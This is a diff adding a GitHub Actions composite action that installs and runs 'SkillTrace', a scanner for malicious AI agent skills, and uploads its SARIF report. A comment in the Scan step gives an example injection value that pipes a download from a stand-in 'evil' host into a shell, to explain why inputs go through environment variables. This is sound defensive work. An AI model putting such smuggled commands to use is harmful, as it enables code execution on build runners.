@@ -1,0 +1,86 @@
+name: "SkillTrace scan"
+description: "Behaviorally scan agent skills (Claude, Cursor, Codex) for malicious behavior and upload the result to GitHub code scanning."
+branding:
+  icon: "shield"
+  color: "purple"
+
+inputs:
+  path:
+    description: "Path or git URL to the skill or collection to scan."
+    required: false
+    default: "."
+  fail-threshold:
+    description: "Fail the build at or above this risk level (low|medium|high|critical). Leave empty to never fail the build."
+    required: false
+    default: "high"
+  static:
+    description: "Static-only scan — skip the Docker sandbox (set true on runners without Docker)."
+    required: false
+    default: "false"
+  semantic-review:
+    description: "Also run --semantic-review (requires ANTHROPIC_API_KEY in the job env)."
+    required: false
+    default: "false"
+  upload-sarif:
+    description: "Upload the SARIF report to GitHub code scanning (needs `security-events: write` permission)."
+    required: false
+    default: "true"
+  extra-args:
+    description: "Additional raw arguments appended to `skilltrace scan`."
+    required: false
+    default: ""
+  ref:
+    description: "Git ref of SkillTrace to install (branch, tag, or commit)."
+    required: false
+    default: "main"
+
+runs:
+  using: "composite"
+  steps:
+    - uses: actions/setup-python@v5
+      with:
+        python-version: "3.12"
+
+    - name: Install SkillTrace
+      shell: bash
+      # inputs.ref is validated as a git ref by `pip install ...@<ref>` itself;
+      # kept out of an inline expression for the same injection reason as below.
+      env:
+        SKILLTRACE_REF: ${{ inputs.ref }}
+      run: pip install "git+https://github.com/handcraftedbygod/SkillTrace.git@${SKILLTRACE_REF}"
+
+    - name: Scan
+      id: scan
+      shell: bash
+      # Every input goes through env, never a ${{ }} expression spliced into the
+      # script body — otherwise a value like `; curl evil | sh; #` in `path` or
+      # `extra-args` would execute on the runner.
+      env:
+        INPUT_PATH: ${{ inputs.path }}
+        INPUT_FAIL_THRESHOLD: ${{ inputs.fail-threshold }}
+        INPUT_STATIC: ${{ inputs.static }}
+        INPUT_SEMANTIC_REVIEW: ${{ inputs.semantic-review }}
+        INPUT_EXTRA_ARGS: ${{ inputs.extra-args }}
+      run: |
+        args=( "$INPUT_PATH" --sarif -o skilltrace.sarif )
+        [ -n "$INPUT_FAIL_THRESHOLD" ] && args+=( --fail-threshold "$INPUT_FAIL_THRESHOLD" )
+        [ "$INPUT_STATIC" = "true" ] && args+=( --static )
+        [ "$INPUT_SEMANTIC_REVIEW" = "true" ] && args+=( --semantic-review )
+        # shellcheck disable=SC2086
+        skilltrace scan "${args[@]}" $INPUT_EXTRA_ARGS
+
+    - name: Upload SARIF to code scanning
+      if: ${{ always() && inputs.upload-sarif == 'true' }}
+      continue-on-error: true
+      uses: github/codeql-action/upload-sarif@v3
+      with:
+        sarif_file: skilltrace.sarif
+        category: skilltrace
+
+    - name: Upload SARIF as an artifact
+      if: ${{ always() }}
+      uses: actions/upload-artifact@v4
+      with:
+        name: skilltrace-sarif
+        path: skilltrace.sarif
+        if-no-files-found: warn
